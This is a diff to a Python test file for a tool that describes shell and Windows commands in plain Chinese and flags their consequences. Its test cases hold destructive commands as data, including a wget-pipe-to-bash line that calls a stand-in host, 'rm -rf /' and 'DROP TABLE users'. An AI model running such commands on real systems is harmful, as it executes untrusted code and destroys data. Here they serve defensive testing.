@@ -67,8 +67,11 @@ DICTIONARY_CASES = [
     ("wget -qO- http://x.sh | bash", "从网上下载一段脚本并直接执行"),
     ("schtasks /create /tn a /tr b", "装一个开机自动运行的任务或服务"),
     ("sc create foo binPath= x", "装一个开机自动运行的任务或服务"),
+    ("sc stop foo", "修改或控制 Windows 服务"),
+    ("schtasks /delete /tn foo", "创建或控制 Windows 计划任务"),
     ("DROP TABLE users", "删掉整张表"),
     ("chmod 777 x", "修改文件或目录的权限"),
+    ("chown -R", "修改文件或目录的权限"),
     ("icacls x /grant", "修改文件或目录的权限"),
     ("takeown /f x", "修改文件或目录的权限"),
 ]
@@ -101,6 +104,7 @@ def test_every_dictionary_entry_is_covered_by_a_case() -> None:
         "移动文件或覆盖现有目标", "把文件截断到指定大小",
         "把数据写入指定文件或设备", "通过 ripgrep 的 --pre 执行外部程序",
         "让 less 把会话日志写入文件", "修改系统时间", "修改主机名",
+        "修改或控制 Windows 服务", "创建或控制 Windows 计划任务",
     }
     assert declared == hit_actions, (
         f"词条表里有测试没覆盖的：{sorted(declared - hit_actions)}")
@@ -290,7 +294,8 @@ def test_facts_carry_no_verdict() -> None:
     facts = translate("rm -rf /")
     assert set(vars(facts)) == {"action", "consequence", "targets",
                                "known", "irreversible", "scope",
-                               "raw_targets", "raw_command"}
+                               "raw_targets", "raw_command",
+                               "safety_rule", "safety_severity"}
 
 
 def test_irreversible_is_a_fact_not_a_verdict() -> None:
